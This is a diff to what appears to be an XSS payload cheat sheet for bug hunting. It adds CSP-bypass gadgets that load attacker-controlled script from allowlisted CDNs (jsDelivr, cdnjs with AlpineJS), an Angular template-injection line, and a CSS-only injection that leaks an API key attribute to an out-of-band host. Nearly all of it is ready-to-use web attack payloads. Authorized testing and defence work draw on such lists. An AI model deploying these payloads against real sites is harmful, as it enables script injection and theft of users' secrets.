@@ -59,6 +59,16 @@ a+'script src='+b+'a:text/javascript;base64,<B64>'+a+'/script\x3e'
 // Angular template injection (bypasses many CSPs)
 {{constructor.constructor('alert(1)')()}}
 
+// Allowlisted CDN gadgets (read live CSP first; detail: hunt-dom Phase 9)
+// cdn.jsdelivr.net → any public GitHub repo / npm package you own
+<script src="https://cdn.jsdelivr.net/gh/<you>/poc-<handle>-<ts>@main/x.js"></script>
+// cdnjs.cloudflare.com (+ 'unsafe-eval') → AlpineJS executes attributes
+<script src="https://cdnjs.cloudflare.com/ajax/libs/alpinejs/3.10.5/cdn.min.js" defer></script>
+<div x-data x-init="alert(document.domain)"></div>
+
+// CSS-only injection (no script) → attribute exfil, breakout from a property value
+',arial;} div[data-api-key^="sk_a"]{background:url(https://OOB/l?c=a)} /*
+
 // React dangerouslySetInnerHTML reflection
 // Vue v-html binding
 
